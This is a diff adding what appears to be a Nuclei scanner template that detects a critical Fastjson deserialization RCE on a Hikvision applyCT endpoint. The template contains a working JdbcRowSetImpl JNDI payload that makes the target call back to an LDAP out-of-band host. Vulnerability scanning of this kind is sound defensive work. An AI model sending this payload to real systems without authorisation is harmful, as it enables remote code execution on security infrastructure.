@@ -1,0 +1,40 @@
+id: hikvision-fastjson-rce
+info:
+  name: HIKVISION applyCT Fastjson - Remote Command Execution
+  severity: critical
+  tags:
+  - hikvision
+  - fastjson
+  - rce
+  - oast
+  - vuln
+requests:
+- raw:
+  - 'POST /bic/ssoService/v1/applyCT HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/json
+
+
+    {"a":{"@type":"java.lang.Class","val":"com.sun.rowset.JdbcRowSetImpl"},"b":{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://{{interactsh-url}}","autoCommit":true},"hfe4zyyzldp":"="}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"code":'
+    - '"msg":'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/json
